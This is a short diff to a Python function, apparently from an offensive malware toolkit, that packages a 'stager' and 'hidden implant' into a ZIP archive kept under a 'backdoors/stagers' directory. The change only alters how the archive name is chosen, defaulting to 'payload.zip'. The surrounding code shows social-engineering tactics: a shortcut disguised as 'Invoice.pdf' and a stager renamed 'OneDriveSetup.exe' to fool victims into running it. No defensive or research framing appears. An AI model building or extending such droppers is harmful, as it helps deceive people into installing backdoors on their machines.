@@ -53,7 +53,6 @@ def embed_in_zip(cfg: dict) -> bool:
     section("Package Stager + Hidden Implant in ZIP")
 
     lnk_dir     = resolve_dir(cfg.get("lnk_output_dir", "backdoors/stagers"))
-    lnk_name    = cfg.get("lnk_name", "Invoice.pdf")
     stager_name = cfg.get("stager_filename", "stager_release.exe")
     stager_exe  = ROOT / "backdoors" / "stagers" / stager_name
     if not stager_exe.exists():
@@ -74,9 +73,7 @@ def embed_in_zip(cfg: dict) -> bool:
         return False
 
     stager_name = cfg.get("zip_stager_name", "OneDriveSetup.exe")
-    _zip_cfg    = cfg.get("zip_filename")
-    zip_name    = _zip_cfg if _zip_cfg else Path(Path(lnk_name).stem).stem + ".zip"
-    info(f"zip_filename cfg={_zip_cfg!r}  →  {zip_name}")
+    zip_name    = cfg.get("zip_filename", "payload.zip")
     zip_path    = lnk_dir / zip_name
     lnk_dir.mkdir(parents=True, exist_ok=True)
 
